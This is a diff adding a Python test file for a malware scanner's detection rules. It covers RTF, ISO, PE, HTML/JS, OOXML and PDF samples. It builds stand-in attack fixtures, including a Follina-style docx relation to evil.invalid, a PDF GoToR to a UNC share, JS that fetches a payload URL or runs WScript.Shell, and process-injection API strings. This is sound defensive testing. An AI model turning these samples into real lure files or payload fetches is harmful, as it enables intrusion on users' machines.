@@ -1,0 +1,368 @@
+"""Targeted unit, edge-case, and anti-FP tests for Spec 020 (DET-005)."""
+
+from __future__ import annotations
+
+import base64
+import io
+import struct
+import zipfile
+from pathlib import Path
+
+import pikepdf
+
+from malaz.analysis.clamav import ClamAVScanner
+from malaz.analysis.windows_av import WindowsDefenderScanner
+from malaz.core import magic
+from malaz.core.dispatcher import Dispatcher, _find_disk_image_executables
+from malaz.core.js_deobf import deobfuscate_js_detailed
+from malaz.core.ooxml_rels import external_relationships
+from malaz.core.rtf_extract import inspect_rtf_exploits, iter_rtf_objects
+from malaz.models import AnalysisContext, RiskLevel, ScanResult
+from malaz.pipelines import pe_pipeline as pe_mod
+from malaz.pipelines.generic_pipeline import GenericPipeline
+from malaz.pipelines.office_pipeline import OfficePipeline
+from malaz.pipelines.pdf_pipeline import PdfPipeline
+from malaz.pipelines.pe_pipeline import PePipeline
+from malaz.pipelines.web_pipeline import WebContentPipeline
+
+
+def _no_av_dispatcher() -> Dispatcher:
+    return Dispatcher(
+        av_scanner=WindowsDefenderScanner(enabled=False),
+        clam_scanner=ClamAVScanner(enabled=False),
+    )
+
+
+def _build_ole1_object(class_name: bytes, native_data: bytes) -> bytes:
+    """Build a minimal MS-OLEDS OLE1 embedded ObjectHeader."""
+    cls_nul = class_name + b"\x00"
+    return (
+        b"\x01\x05\x00\x00"  # OLEVersion
+         b"\x02\x00\x00\x00"  # FormatID = Embedded
+        + struct.pack("<I", len(cls_nul))
+        + cls_nul
+        + struct.pack("<II", 0, 0)  # TopicName, ItemName empty
+        + struct.pack("<I", len(native_data))
+        + native_data
+    )
+
+
+def _minimal_pe_bytes(*, has_security_dir: bool = False, has_clr: bool = False, extra: bytes = b"") -> bytes:
+    """Build a minimal valid PE32 binary with controllable Security & CLR directories."""
+    dos = bytearray(0x80)
+    dos[0:2] = b"MZ"
+    struct.pack_into("<I", dos, 0x3C, 0x80)
+
+    pe_sig = b"PE\x00\x00"
+    # Machine=i386, NumberOfSections=1, SizeOfOptionalHeader=224, Characteristics=0x0102
+    coff = struct.pack("<HHIIIHH", 0x014C, 1, 0, 0, 0, 224, 0x0102)
+    opt = bytearray(224)
+    struct.pack_into("<H", opt, 0, 0x10B)  # PE32
+    struct.pack_into("<I", opt, 16, 0x1000)  # AddressOfEntryPoint
+    struct.pack_into("<I", opt, 28, 0x400000)  # ImageBase
+    struct.pack_into("<I", opt, 32, 0x1000)  # SectionAlignment
+    struct.pack_into("<I", opt, 36, 0x200)  # FileAlignment
+    struct.pack_into("<I", opt, 56, 0x2000)  # SizeOfImage
+    struct.pack_into("<I", opt, 60, 0x200)  # SizeOfHeaders
+    struct.pack_into("<I", opt, 92, 16)  # NumberOfRvaAndSizes
+    if has_security_dir:
+        # DataDirectory[4] at opt offset 96 + 4*8 = 128
+        struct.pack_into("<II", opt, 96 + 4 * 8, 0x400, 0x20)
+    if has_clr:
+        # DataDirectory[14] at opt offset 96 + 14*8 = 208
+        struct.pack_into("<II", opt, 96 + 14 * 8, 0x1000, 0x48)
+
+    sec_raw_size = max(0x200, ((len(extra) + 0x1FF) // 0x200) * 0x200)
+    sec = bytearray(40)
+    sec[0:5] = b".text"
+    struct.pack_into("<IIII", sec, 8, sec_raw_size, 0x1000, sec_raw_size, 0x200)
+    struct.pack_into("<I", sec, 36, 0x60000020)
+
+    headers = bytes(dos) + pe_sig + coff + bytes(opt) + bytes(sec)
+    headers = headers.ljust(0x200, b"\x00")
+    body = extra.ljust(sec_raw_size, b"\x00")
+    return headers + body
+
+
+# === Package A: RTF ===
+
+def test_rtf_obfuscated_header_detected_and_flagged(tmp_path: Path):
+    """Spec 020 (Paket A): {\\rt without trailing 'f' routes to RTF and flags RTF_OBFUSCATED_HEADER."""
+    raw = b"{\\rt1\\ansi\\deff0 Hello}"
+    assert magic.detect(raw).type == "rtf"
+    assert magic.detect(b"  \x00{\\RT1\\ansi}").type == "rtf"
+    assert inspect_rtf_exploits(raw).obfuscated_header is True
+    assert inspect_rtf_exploits(b"{\\rtf1\\ansi Hello}").obfuscated_header is False
+
+    f = tmp_path / "obf.rtf"
+    f.write_bytes(raw)
+    res = _no_av_dispatcher().scan_path(f)
+    ids = {i.rule_id for i in res.all_indicators()}
+    assert res.detected_type == "rtf"
+    assert "RTF_OBFUSCATED_HEADER" in ids
+    assert res.risk_level in (RiskLevel.YELLOW, RiskLevel.RED)
+
+
+def test_rtf_ole1_unwrapping_and_equation_exploit():
+    """Spec 020 (Paket A): OLE1 ObjectHeader in obfuscated \\objdata unwraps & flags Equation.3."""
+    ole_payload = b"\xd0\xcf\x11\xe0\xa1\xb1\x1a\xe1" + b"\x00" * 64
+    ole1 = _build_ole1_object(b"Equation.3", ole_payload)
+    # Obfuscated: no space after \objdata, nested {\*\ignorable} group inside hex
+    hex_str = ole1.hex().encode("ascii")
+    rtf = (
+        b"{\\rtf1\\object\\objemb\\objupdate{\\objdata"
+        + hex_str[:16]
+        + b"{\\*\\junk 1234deadbeef}"
+        + hex_str[16:]
+        + b"}}"
+    )
+    extracted = list(iter_rtf_objects(rtf))
+    assert len(extracted) == 1
+    assert extracted[0][0].startswith("embedded_ole_")
+    assert extracted[0][1] == ole_payload
+
+    findings = inspect_rtf_exploits(rtf)
+    assert findings.equation_editor is True
+    assert findings.auto_object is True
+    assert "Equation.3" in findings.object_classes
+
+    ctx = AnalysisContext(path=Path("eq.rtf"), data=rtf, size=len(rtf), detected_type="rtf")
+    inds = GenericPipeline().analyze(ctx)
+    ids = {i.rule_id for i in inds}
+    assert "RTF_EQUATION_EXPLOIT" in ids
+    assert "RTF_ACTIVE_OBJECT" in ids
+
+
+def test_rtf_benign_plain_stays_clean():
+    raw = b"{\\rtf1\\ansi\\deff0 Regular business letter text.}"
+    findings = inspect_rtf_exploits(raw)
+    assert not findings.obfuscated_header
+    assert not findings.equation_editor
+    assert not findings.auto_object
+    assert not findings.external_field
+
+
+# === Package B: Disk-Image MOTW-Bypass ===
+
+def test_disk_image_executable_rule_fires_and_benign_stays_clean(tmp_path: Path, monkeypatch):
+    """Spec 020 (Paket B): ISO containing an executable emits ARCH_DISK_IMAGE_EXECUTABLE (30)."""
+    iso_bytes = b"\x00" * 0x8001 + b"CD001" + b"\x00" * 2048
+    pe_bytes = _minimal_pe_bytes()
+
+    disp = _no_av_dispatcher()
+    monkeypatch.setattr(
+        disp,
+        "_scan_sevenzip_members",
+        lambda data, depth, sz_suffix, budget, truncated_prefix: [
+            ScanResult(path="payload.exe", detected_type="pe")
+        ],
+    )
+    iso_path = tmp_path / "lure.iso"
+    iso_path.write_bytes(iso_bytes)
+    res = disp.scan_path(iso_path)
+    ids = {i.rule_id for i in res.all_indicators()}
+    assert "ARCH_DISK_IMAGE_EXECUTABLE" in ids
+    assert res.risk_level in (RiskLevel.YELLOW, RiskLevel.RED)
+
+    # Benign ISO containing only a text document must NOT fire ARCH_DISK_IMAGE_EXECUTABLE
+    monkeypatch.setattr(
+        disp,
+        "_scan_sevenzip_members",
+        lambda data, depth, sz_suffix, budget, truncated_prefix: [
+            ScanResult(path="readme.txt", detected_type="text")
+        ],
+    )
+    res_benign = disp.scan_path(iso_path)
+    assert "ARCH_DISK_IMAGE_EXECUTABLE" not in {i.rule_id for i in res_benign.all_indicators()}
+    assert _find_disk_image_executables([ScanResult(path="sub/doc.pdf", detected_type="pdf")]) == []
+    assert pe_bytes[:2] == b"MZ"
+
+
+# === Package C: PE In-Memory PE_UNSIGNED + .NET ===
+
+def test_pe_in_memory_unsigned_and_dotnet_heuristics(monkeypatch):
+    """Spec 020 (Paket C): in-memory unsigned PE gets PE_UNSIGNED; unsigned .NET gets PE_DOTNET_SUSPICIOUS."""
+    monkeypatch.setattr(pe_mod, "_signature_facts", lambda ctx: None)
+    pipe = PePipeline()
+
+    # 1. In-memory unsigned PE (non-existent path, empty Security Dir) -> PE_UNSIGNED
+    pe_nosig = _minimal_pe_bytes(has_security_dir=False)
+    ctx_mem = AnalysisContext(
+        path=Path("archive.zip::inner.exe"),
+        data=pe_nosig,
+        size=len(pe_nosig),
+        detected_type="pe",
+    )
+    ids_mem = {i.rule_id for i in pipe.analyze(ctx_mem)}
+    assert "PE_UNSIGNED" in ids_mem
+
+    # 2. In-memory PE WITH Security Dir -> NO structural PE_UNSIGNED
+    pe_sig = _minimal_pe_bytes(has_security_dir=True)
+    ctx_sig = AnalysisContext(
+        path=Path("archive.zip::signed.exe"),
+        data=pe_sig,
+        size=len(pe_sig),
+        detected_type="pe",
+    )
+    assert "PE_UNSIGNED" not in {i.rule_id for i in pipe.analyze(ctx_sig)}
+
+    # 3. Unsigned .NET PE with injection APIs -> PE_DOTNET_SUSPICIOUS (30)
+    pe_dn = _minimal_pe_bytes(
+        has_clr=True,
+        extra=b"VirtualAllocEx\x00WriteProcessMemory\x00CreateRemoteThread\x00",
+    )
+    ctx_dn = AnalysisContext(
+        path=Path("archive.zip::agent.exe"),
+        data=pe_dn,
+        size=len(pe_dn),
+        detected_type="pe",
+    )
+    dn_inds = {i.rule_id: i for i in pipe.analyze(ctx_dn)}
+    assert "PE_DOTNET_SUSPICIOUS" in dn_inds
+    assert dn_inds["PE_DOTNET_SUSPICIOUS"].weight == 30
+
+    # 4. Validly signed .NET PE with same strings -> NO PE_DOTNET_SUSPICIOUS
+    monkeypatch.setattr(pe_mod, "authenticode_status", lambda ctx: "Valid")
+    assert "PE_DOTNET_SUSPICIOUS" not in {i.rule_id for i in pipe.analyze(ctx_dn)}
+
+    # 5. Benign unsigned .NET PE with only SmtpClient (no capture API) -> NO PE_DOTNET_SUSPICIOUS
+    monkeypatch.setattr(pe_mod, "authenticode_status", lambda ctx: "NotSigned")
+    pe_benign_dn = _minimal_pe_bytes(has_clr=True, extra=b"SmtpClient\x00System.Net.Mail\x00")
+    ctx_bdn = AnalysisContext(
+        path=Path("archive.zip::mailer.exe"),
+        data=pe_benign_dn,
+        size=len(pe_benign_dn),
+        detected_type="pe",
+    )
+    assert "PE_DOTNET_SUSPICIOUS" not in {i.rule_id for i in pipe.analyze(ctx_bdn)}
+
+
+# === Package D: HTML & JS Deobfuscation ===
+
+def test_js_deobf_apply_split_join_and_dean_edwards():
+    """Spec 020 (Paket D.1): fromCharCode.apply, split().join(), and Dean Edwards unpack cleanly."""
+    r1 = deobfuscate_js_detailed(
+        "var s = String.fromCharCode.apply(null, [0x63, 0x6d, 0x64, 0x2e, 0x65, 0x78, 0x65]);"
+    )
+    assert "cmd.exe" in r1.text
+
+    r2 = deobfuscate_js_detailed('var x = "p#o#w#e#r#s#h#e#l#l".split("#").join("");')
+    assert "powershell" in r2.text
+    assert "js_split_join" in r2.techniques
+
+    packed = "eval(function(p,a,c,k,e,d){return p}('0(1)',10,2,'eval|powershell'.split('|')))"
+    r3 = deobfuscate_js_detailed(packed)
+    assert "eval(powershell)" in r3.text
+    assert "dean_edwards_packer" in r3.high_confidence_techniques
+
+
+def test_html_variable_indirection_and_stubs():
+    """Spec 020 (Paket D.2): variable-indirection atob sink and external iframe/script stubs."""
+    pipe = WebContentPipeline()
+    b64 = base64.b64encode(b"<p>hello world obfuscated payload string here</p>").decode("ascii")
+    html_var = f'<html><script>var payload = atob("{b64}"); document.write(payload);</script></html>'.encode()
+    ctx = AnalysisContext(path=Path("lure.html"), data=html_var, size=len(html_var), detected_type="html")
+    ids = {i.rule_id for i in pipe.analyze(ctx)}
+    assert "HTML_OBFUSCATED_SCRIPT" in ids
+
+    stub_iframe = b'<html><body><iframe src="https://phish-portal.invalid/login"></iframe></body></html>'
+    ctx2 = AnalysisContext(
+        path=Path("stub.html"), data=stub_iframe, size=len(stub_iframe), detected_type="html"
+    )
+    assert "HTML_EXTERNAL_REDIRECT" in {i.rule_id for i in pipe.analyze(ctx2)}
+
+    # Benign HTML page with substantial visible text + external script stays clean
+    benign_html = (
+        b"<html><body><h1>Documentation</h1><p>"
+        + b"Legitimate guide content describing offline security tooling. " * 6
+        + b'</p><script src="https://cdn.example.org/app.js"></script></body></html>'
+    )
+    ctx3 = AnalysisContext(
+        path=Path("docs.html"), data=benign_html, size=len(benign_html), detected_type="html"
+    )
+    assert "HTML_EXTERNAL_REDIRECT" not in {i.rule_id for i in pipe.analyze(ctx3)}
+
+
+# === Package E: Script Hardening ===
+
+def test_script_wsh_activex_and_remote_action():
+    """Spec 020 (Paket E): WSH ActiveX .Run() and script+token+URL escalate; IE XHR polyfill stays GREEN."""
+    pipe = GenericPipeline()
+
+    js_wsh = b'var s = new ActiveXObject("WScript.Shell"); s.Run("calc.exe");'
+    ctx1 = AnalysisContext(path=Path("drop.js"), data=js_wsh, size=len(js_wsh), detected_type="js")
+    assert "GEN_LOLBIN_ABUSE" in {i.rule_id for i in pipe.analyze(ctx1)}
+
+    js_url = (
+        b'var x = new ActiveXObject("MSXML2.XMLHTTP"); '
+        b'x.open("GET", "https://payload-host.invalid/a.bin", false);'
+    )
+    ctx2 = AnalysisContext(path=Path("dl.js"), data=js_url, size=len(js_url), detected_type="js")
+    inds2 = {i.rule_id: i for i in pipe.analyze(ctx2)}
+    assert inds2["GEN_SUSPICIOUS_STRINGS"].weight == 25
+
+    # Benign IE polyfill without WSH execution or external URL stays GREEN (weight 0)
+    js_polyfill = b'function xhr() { return new ActiveXObject("Microsoft.XMLHTTP"); }'
+    ctx3 = AnalysisContext(
+        path=Path("polyfill.js"), data=js_polyfill, size=len(js_polyfill), detected_type="js"
+    )
+    inds3 = pipe.analyze(ctx3)
+    assert all(i.weight == 0 for i in inds3)
+
+
+# === Package F: OOXML Active Rels & PDF Decrypted Action Graph ===
+
+def test_ooxml_active_external_rel_and_benign_hyperlink():
+    """Spec 020 (Paket F.1): external oleObject/mhtml escalate to 30; hyperlink stays 5."""
+    def _make_docx(rel_type: str, target: str) -> bytes:
+        buf = io.BytesIO()
+        with zipfile.ZipFile(buf, "w") as zf:
+            zf.writestr("[Content_Types].xml", "<Types/>")
+            zf.writestr(
+                "word/_rels/document.xml.rels",
+                '<?xml version="1.0"?><Relationships '
+                'xmlns="http://schemas.openxmlformats.org/package/2006/relationships">'
+                '<Relationship Id="rId1" '
+                'Type="http://schemas.openxmlformats.org/officeDocument/2006/'
+                f'relationships/{rel_type}" '
+                f'Target="{target}" TargetMode="External"/></Relationships>',
+            )
+        return buf.getvalue()
+
+    follina = _make_docx("oleObject", "  https://evil.invalid/exploit.html!")
+    assert external_relationships(follina) == [("oleObject", "https://evil.invalid/exploit.html!")]
+    ctx_f = AnalysisContext(path=Path("follina.docx"), data=follina, size=len(follina), detected_type="zip")
+    inds_f = {i.rule_id: i for i in OfficePipeline()._ooxml_rels_analysis(ctx_f)}
+    assert "OFFICE_REMOTE_TEMPLATE" in inds_f
+    assert inds_f["OFFICE_REMOTE_TEMPLATE"].weight == 30
+
+    mshtml = _make_docx("hyperlink", "mhtml:http://evil.invalid/x.mht!x.html")
+    ctx_m = AnalysisContext(path=Path("cve.docx"), data=mshtml, size=len(mshtml), detected_type="zip")
+    assert "OFFICE_REMOTE_TEMPLATE" in {i.rule_id for i in OfficePipeline()._ooxml_rels_analysis(ctx_m)}
+
+    benign = _make_docx("hyperlink", "https://example.org/manual")
+    ctx_b = AnalysisContext(path=Path("ok.docx"), data=benign, size=len(benign), detected_type="zip")
+    inds_b = {i.rule_id: i for i in OfficePipeline()._ooxml_rels_analysis(ctx_b)}
+    assert "OFFICE_REMOTE_TEMPLATE" not in inds_b
+    assert inds_b["OFFICE_EXTERNAL_REL"].weight == 5
+
+
+def test_pdf_decrypted_objstm_gotor_detected():
+    """Spec 020 (Paket F.2): owner-encrypted PDF with /GoToR inside /ObjStm triggers PDF_GOTO_EXTERNAL."""
+    pdf = pikepdf.new()
+    pdf.add_blank_page()
+    pdf.Root.OpenAction = pikepdf.Dictionary(
+        S=pikepdf.Name("/GoToR"),
+        F=pikepdf.String("\\\\evil.invalid\\share\\doc.pdf"),
+    )
+    buf = io.BytesIO()
+    pdf.save(
+        buf,
+        object_stream_mode=pikepdf.ObjectStreamMode.generate,
+        encryption=pikepdf.Encryption(owner="secret-owner", user=""),
+    )
+    raw = buf.getvalue()
+    ctx = AnalysisContext(path=Path("enc.pdf"), data=raw, size=len(raw), detected_type="pdf")
+    inds = {i.rule_id for i in PdfPipeline().analyze(ctx)}
+    assert "PDF_GOTO_EXTERNAL" in inds
+    assert "PDF_KW_OpenAction" in inds
